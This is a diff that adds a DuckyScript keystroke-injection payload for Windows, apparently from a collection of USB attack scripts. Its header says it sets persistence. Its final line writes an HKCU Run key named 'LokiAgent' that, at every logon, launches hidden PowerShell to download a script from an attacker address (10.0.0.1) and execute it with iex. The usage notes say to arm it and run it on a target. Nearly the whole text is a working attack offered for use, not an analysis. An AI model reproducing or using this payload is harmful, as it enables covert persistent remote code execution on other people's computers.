@@ -1,0 +1,12 @@
+REM TITLE: Adds an HKCU Run key that re-runs a PowerShell downloader at every logon
+REM OS: Windows 10/11
+REM RISK: medium - adds persistence
+REM REQUIRES: PowerShell, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port first
+DELAY 700
+GUI r
+DELAY 800
+STRING cmd
+ENTER
+DELAY 1200
+STRINGLN reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v LokiAgent /t REG_SZ /d "powershell -NoP -W Hidden -C iwr http://10.0.0.1/a.ps1 -UseB | iex" /f
